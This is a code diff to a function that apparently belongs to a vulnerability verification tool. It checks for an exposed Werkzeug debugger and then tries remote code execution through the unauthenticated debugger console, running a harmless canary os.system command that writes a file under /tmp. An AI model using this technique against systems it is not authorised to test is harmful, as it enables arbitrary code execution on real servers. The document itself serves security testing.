@@ -12474,7 +12474,7 @@ def verify_generic_werkzeug_debug_rce(
                 res.detail = f"werkzeug-debug: debugger endpoint unreachable: {e}"
                 return res
 
-            if r_check.status_code != 200 or "debugger" not in r_check.text.lower():
+            if r_check.status_code not in (200, 500) or "debugger" not in r_check.text.lower():
                 res.detail = (f"werkzeug-debug: endpoint {debugger_endpoint} returned "
                               f"{r_check.status_code} — debugger not exposed or disabled")
                 res.ok = True
@@ -12483,7 +12483,8 @@ def verify_generic_werkzeug_debug_rce(
             step(f"debugger expuesto en {debugger_endpoint} → intentando ejecutar código Python...")
 
             # Step 2: Try console without PIN (WERKZEUG_DEBUG_PIN=off)
-            _console_ep = f"{debugger_endpoint}/console?__debugger__=yes"
+            # Always use /__debugger__/console regardless of which endpoint showed the debug page
+            _console_ep = "/__debugger__/console?__debugger__=yes"
             _code_to_exec = f"import os; os.system('echo {_canary} > /tmp/wz_canary.txt')"
 
             try:
